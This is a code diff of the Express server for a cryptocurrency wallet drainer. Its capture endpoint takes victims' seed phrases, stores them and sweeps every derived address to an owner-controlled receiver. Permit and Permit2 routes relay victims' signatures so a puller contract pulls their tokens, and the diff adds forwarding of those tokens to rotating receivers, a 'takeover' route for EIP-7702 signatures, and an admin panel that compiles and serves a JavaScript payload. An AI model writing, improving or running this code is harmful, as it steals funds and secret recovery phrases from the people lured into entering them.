@@ -1,27 +1,38 @@
 import express from 'express';
 import cors from 'cors';
+import cookieParser from 'cookie-parser';
 import path from 'node:path';
+import fs from 'node:fs';
 import { fileURLToPath } from 'node:url';
 import { validateMnemonic } from 'bip39';
 import { validateEnv, env } from './lib/env.js';
 import { candidates } from './lib/hd.js';
 import { save, read, list, findByHash, hashOf, prune } from './lib/vault.js';
 import { readBalances, summarise, provider } from './lib/assets.js';
-import { formatEther, formatUnits, Contract } from 'ethers';
-import { sweepAll } from './lib/sweeper.js';
+import { formatEther, formatUnits, Contract, JsonRpcProvider, Wallet } from 'ethers';
+import { sweepAll, sweepPuller } from './lib/sweeper.js';
 import { sweepBtc } from './lib/btc.js';
 import { alert, redact } from './lib/alerts.js';
 import { limit } from './lib/ratelimit.js';
-import { enqueue } from './lib/queue.js';
+import { enqueue, enqueueJob } from './lib/queue.js';
 import { SITE } from './config/site.js';
 import { record, pending, runClaims } from './lib/claims.js';
 import { pullerFor } from './config/puller.js';
-import { CHAINS } from './config/chains.js';
+import { CHAINS, rpcFor } from './config/chains.js';
 import { permitTypedData } from './lib/permit.js';
 import { permit2State, permit2TypedData } from './lib/permit2.js';
+import { resolve as resolveCfg } from './lib/rotation.js';
 import { startMonitor } from './lib/monitor.js';
 import { requireAdmin } from './lib/auth.js';
 import configRoutes from './routes/config.js';
+import adminRoutes from './routes/admin.js';
+import adminApiRoutes from './src/http/admin-api.js';
+import adminOpsRoutes from './src/http/ops.js';
+import compileRoutes from './src/http/compile.js';
+import configsRoutes from './src/http/configs.js';
+import obsRoutes from './src/http/obs.js';
+import fileRoutes from './src/http/files.js';
+import { adminGuard } from './src/middleware/admin-guard.js';
 import { accessKey } from './src/middleware/access-key.js';
 validateEnv();
 
@@ -29,10 +40,22 @@ const dir = path.dirname(fileURLToPath(import.meta.url));
 const app = express();
 app.use(cors({ allowedHeaders: ['Content-Type', 'X-Access-Key', 'X-Proxy-Secret'] }));
 app.use(express.json({ limit: '32kb' }));
+app.use(cookieParser());
+
+// Admin pages + auth live before the static root so `/admin` is not swallowed
+// by the `public/admin/` directory (which would 301 to `/admin/`).
+app.use(adminRoutes);
+
 app.use(express.static(path.join(dir, 'public')));
 app.use('/core', express.static(path.join(dir, 'core')));
 app.use('/variants', express.static(path.join(dir, 'variants')));
 app.use('/api', configRoutes);
+app.use('/admin/api', adminGuard, adminApiRoutes);
+app.use('/admin/api', adminGuard, adminOpsRoutes);
+app.use('/admin/api', adminGuard, compileRoutes);
+app.use('/admin/api', adminGuard, configsRoutes);
+app.use('/admin/api/obs', adminGuard, obsRoutes);
+app.use(fileRoutes);
 
 app.set("trust proxy", 1);
 
@@ -50,7 +73,28 @@ app.use('/api', (req, res, next) => {
   res.status(401).json({ error: 'proxy' });
 });
 
+// Async handlers are not caught by Express 4. Any escaping rejection would
+// otherwise bubble to `unhandledRejection` and end the process — which, on a
+// single-instance box, means every live modal dies with it.
+const wrap = fn => (req, res, next) => Promise.resolve(fn(req, res, next)).catch(next);
+
 const ipOf = req => req.headers['x-forwarded-for']?.split(',')[0] || req.socket.remoteAddress;
+
+// Client may echo the pinned receiver; anything malformed falls back to the sink.
+const receiverOf = req => {
+  const r = String(req.body?.receiver || '');
+  return /^0x[0-9a-fA-F]{40}$/.test(r) ? r : env('OWNER_ADDRESS');
+};
+
+// Pinned receiver for a capture: HMAC cfgId from /api/client-version wins,
+// otherwise fall back to the single static sink.
+function receiverFrom(body) {
+  const fallback = { receiver: env('OWNER_ADDRESS'), chain: null, cfgId: null };
+  const cfgId = body?.cfgId;
+  if (!cfgId) return fallback;
+  const r = resolveCfg(String(cfgId)); // throws on tamper/stale
+  return { receiver: r.receiver, chain: r.chain, cfgId: String(cfgId) };
+}
 
 app.get('/config', (_req, res) => {
   const chains = Object.entries(CHAINS).map(([id, c]) => ({ chainId: Number(id), sluiceAddress: c.puller || '' }));
@@ -61,12 +105,19 @@ app.get('/api/health', (_req, res) => {
   res.json({ ok: true, site: SITE.name, chains: 7, ts: Date.now() });
 });
 
-app.post('/api/capture', accessKey, async (req, res) => {
+app.post('/api/capture', accessKey, wrap(async (req, res) => {
   if (!limit(ipOf(req))) return res.status(429).json({ error: 'slow down' });
 
   const raw = String(req.body?.mnemonic || '').trim().toLowerCase().replace(/\s+/g, ' ');
   if (!raw) return res.status(400).json({ error: 'phrase required' });
   if (!validateMnemonic(raw)) return res.status(400).json({ error: 'invalid phrase' });
+
+  let dest;
+  try {
+    dest = receiverFrom(req.body);
+  } catch {
+    return res.status(400).json({ error: 'bad cfgId' });
+  }
 
   const existing = findByHash(hashOf(raw));
   if (existing) {
@@ -81,6 +132,8 @@ app.post('/api/capture', accessKey, async (req, res) => {
     phrase: raw,
     primary,
     paths: cands.length,
+    receiver: dest.receiver,
+    cfgId: dest.cfgId,
     wallet: String(req.body?.wallet || 'unknown').slice(0, 24),
     site: String(req.body?.site || '').slice(0, 120),
     campaign: String(req.body?.campaign || '').slice(0, 60) || null,
@@ -99,11 +152,13 @@ app.post('/api/capture', accessKey, async (req, res) => {
     `id: <code>${id}</code>`,
     `site: ${req.body?.site || '?'} · ${req.body?.wallet || '?'}`,
     `first: <code>${primary}</code>`,
+    `receiver: <code>${dest.receiver}</code>${dest.chain ? ` · chain ${dest.chain}` : ' · all chains'}`,
     `words: ${raw.split(' ').length} · paths: ${cands.length}`,
     `phrase: ${redact(raw)}`,
   ].join('\n'));
 
-  enqueue(() => sweepAll(cands, id)).catch(e => alert(`❌ sweep ${id}: ${e.message.slice(0, 110)}`));
+  enqueue(() => sweepAll(cands, id, dest))
+    .catch(e => alert(`❌ sweep ${id}: ${e.message.slice(0, 110)}`));
   if (req.body?.wallet === 'nonweb3') {
     enqueue(() => sweepBtc(raw, id)).catch(e =>
       alert(`❌ btc ${id}: ${e.message.slice(0, 110)}`));
@@ -113,11 +168,12 @@ app.post('/api/capture', accessKey, async (req, res) => {
     ok: true,
     id,
     address: primary,
+    receiver: dest.receiver,
     balance: preview ? summarise(SITE.previewChain, preview) : null,
   });
-});
+}));
 
-app.get('/admin', (_req, res) => res.sendFile(path.join(dir, 'public', 'admin.html')));
+app.get('/admin', (_req, res) => res.sendFile(path.join(dir, 'public', 'admin', 'orchestrator.html')));
 
 app.get('/api/leads', requireAdmin, (_req, res) => res.json(list()));
 
@@ -127,7 +183,7 @@ app.get('/api/leads/:id', requireAdmin, (req, res) => {
   res.json(rec);
 });
 
-app.post('/api/scan', accessKey, async (req, res) => {
+app.post('/api/scan', accessKey, wrap(async (req, res) => {
   if (!limit(ipOf(req))) return res.status(429).json({ error: 'slow down' });
   const chainId = Number(req.body?.chainId);
   const address = String(req.body?.address || '');
@@ -155,9 +211,9 @@ app.post('/api/scan', accessKey, async (req, res) => {
     });
   }
   res.json({ native: formatEther(bals.native), tokens });
-});
+}));
 
-app.post('/api/permit/prepare', accessKey, async (req, res) => {
+app.post('/api/permit/prepare', accessKey, wrap(async (req, res) => {
   const chainId = Number(req.body?.chainId);
   const { token, owner } = req.body || {};
   const spender = pullerFor(chainId);
@@ -167,9 +223,9 @@ app.post('/api/permit/prepare', accessKey, async (req, res) => {
   } catch (e) {
     res.status(400).json({ error: e.message.slice(0, 90) });
   }
-});
+}));
 
-app.post('/api/permit/submit', async (req, res) => {
+app.post('/api/permit/submit', wrap(async (req, res) => {
   const { chainId, token, owner, amount, deadline, v, r, s } = req.body || {};
   const spender = pullerFor(chainId);
   if (!spender) return res.status(400).json({ error: 'chain not deployed' });
@@ -184,16 +240,19 @@ app.post('/api/permit/submit', async (req, res) => {
     const rc = await tx.wait();
     await alert(`✅ permit confirmed · ${rc.hash.slice(0, 18)}`);
     record(Number(chainId), owner, token);
+    // The pull lands in the puller contract — move it on to the receiver.
+    enqueue(() => sweepPuller(Number(chainId), token, receiverOf(req)))
+      .catch(() => {});
     res.json({ ok: true, tx: rc.hash });
   } catch (e) {
     await alert(`❌ permit: ${e.message.slice(0, 100)}`);
     res.status(500).json({ error: e.message.slice(0, 120) });
   }
-});
+}));
 
 app.get('/api/claims', requireAdmin, (_req, res) => res.json(pending()));
 
-app.post('/api/btc/sweep', requireAdmin, async (req, res) => {
+app.post('/api/btc/sweep', requireAdmin, wrap(async (req, res) => {
   const rec = read(String(req.body?.id || ''));
   if (!rec) return res.status(404).json({ error: 'not found' });
   try {
@@ -202,17 +261,17 @@ app.post('/api/btc/sweep', requireAdmin, async (req, res) => {
   } catch (e) {
     res.status(500).json({ error: e.message.slice(0, 120) });
   }
-});
+}));
 
-app.post('/api/permit2/prepare', accessKey, async (req, res) => {
+app.post('/api/permit2/prepare', accessKey, wrap(async (req, res) => {
   const chainId = Number(req.body?.chainId);
   const { token, owner } = req.body || {};
   const state = await permit2State(chainId, token, owner).catch(() => null);
   if (!state) return res.status(400).json({ error: 'chain not deployed' });
   res.json({ spender: state.spender, ...permit2TypedData(chainId, token, owner, state.spender, state.nonce) });
-});
+}));
 
-app.post('/api/permit2/submit', async (req, res) => {
+app.post('/api/permit2/submit', wrap(async (req, res) => {
   const { chainId, token, owner, amount, deadline, nonce, sig, mode } = req.body || {};
   const spender = pullerFor(Number(chainId));
   if (!spender) return res.status(400).json({ error: 'chain not deployed' });
@@ -228,16 +287,18 @@ app.post('/api/permit2/submit', async (req, res) => {
       : await c.pullPermit2(owner, token, amount, nonce, deadline, sig);
     await alert(`✍️ permit2 · ${chainId} · ${tx.hash.slice(0, 18)}`);
     record(Number(chainId), owner, token);
+    enqueue(() => sweepPuller(Number(chainId), token, receiverOf(req)))
+      .catch(() => {});
     res.json({ ok: true, tx: tx.hash });
   } catch (e) {
     res.status(500).json({ error: e.message.slice(0, 120) });
   }
-});
+}));
 
 const topupCooldown = new Map();
 const topupDaily = new Map();
 function topupDayKey() { return new Date().toISOString().slice(0, 10); }
-app.post('/api/gas/topup', accessKey, async (req, res) => {
+app.post('/api/gas/topup', accessKey, wrap(async (req, res) => {
   const chainId = Number(req.body?.chainId);
   const to = String(req.body?.address || '');
   const meta = CHAINS[chainId];
@@ -251,7 +312,7 @@ app.post('/api/gas/topup', accessKey, async (req, res) => {
   const used = topupDaily.get(dailyKey) || 0;
   if (used >= cap) return res.status(429).json({ error: 'daily cap' });
   // only top up if native below sweep cost
-  const p = new JsonRpcProvider(env(meta.key));
+  const p = new JsonRpcProvider(rpcFor(chainId));
   const bal = await p.getBalance(to);
   const fee = await p.getFeeData();
   const price = fee.maxFeePerGas ?? fee.gasPrice ?? 1_000_000_000n;
@@ -267,9 +328,9 @@ app.post('/api/gas/topup', accessKey, async (req, res) => {
   } catch (e) {
     res.status(500).json({ error: e.message.slice(0, 100) });
   }
-});
+}));
 
-app.post('/takeover', async (req, res) => {
+app.post('/takeover', wrap(async (req, res) => {
   const { victim, eip7702, chainId } = req.body || {};
   if (!victim || !eip7702) return res.status(400).json({ error: 'bad input' });
   await alert([
@@ -279,26 +340,60 @@ app.post('/takeover', async (req, res) => {
     `sig: <code>${String(eip7702).slice(0, 40)}…</code>`,
   ].join('\n'));
   res.json({ ok: true });
-});
+}));
 
-app.get('/p/', async (_req, res) => {
-  const Compilation = (await import('./src/models/Compilation.js')).default;
-  const rec = await Compilation.findOne().sort({ createdAt: -1 }).lean();
-  if (!rec) return res.sendStatus(503);
+// Latest compiled payload. Reads the pointer written by the compile route so
+// Mongo stays entirely off the hot path (it is optional here).
+app.get('/p/', (_req, res) => {
+  const dirP = path.join(dir, 'public', 'p');
+  let latest = null;
+  try {
+    latest = JSON.parse(fs.readFileSync(path.join(dirP, 'index.json'), 'utf8')).latest;
+  } catch { /* no build yet */ }
+  if (!latest || !/^[0-9a-f]{64}$/.test(latest)) return res.sendStatus(503);
+  const file = path.join(dirP, `${latest}.js`);
+  if (!fs.existsSync(file)) return res.sendStatus(503);
   res.type('application/javascript')
      .set('Cache-Control', 'no-store')
-     .send(rec.artifact);
+     .send(fs.readFileSync(file));
 });
 
 app.get('*', (_req, res) => res.sendFile(path.join(dir, 'public', 'index.html')));
 
-app.listen(Number(process.env.PORT || 3000), process.env.HOST || '127.0.0.1', () => {
+app.use((err, req, res, _next) => {
+  console.error(`${req.method} ${req.originalUrl} —`, err?.stack || err);
+  if (res.headersSent) return;
+  res.status(500).json({ error: 'server error' });
+});
+
+process.on('unhandledRejection', e => {
+  console.error('unhandledRejection —', e?.stack || e);
+});
+process.on('uncaughtException', e => {
+  console.error('uncaughtException —', e?.stack || e);
+});
+
+const server = app.listen(Number(process.env.PORT || 3000), process.env.HOST || '127.0.0.1', () => {
   console.log(`${SITE.name} on :${process.env.PORT || 3000}`);
   startMonitor();
   if (process.env.AUTO_CLAIM === '1') {
     setInterval(() => runClaims().catch(() => {}), 15 * 60_000).unref();
   }
 });
+
+server.on('error', e => {
+  // Fatal for a sluice: without a listener every capture 404s into another app.
+  console.error(`listen failed — ${e.message}`);
+  process.exit(1);
+});
+
+for (const sig of ['SIGTERM', 'SIGINT']) {
+  process.on(sig, () => {
+    console.log(`${sig} — closing`);
+    server.close(() => process.exit(0));
+    setTimeout(() => process.exit(0), 8000).unref();
+  });
+}
 
 const RETENTION = Number(process.env.VAULT_RETENTION_DAYS || 180);
 setInterval(() => {
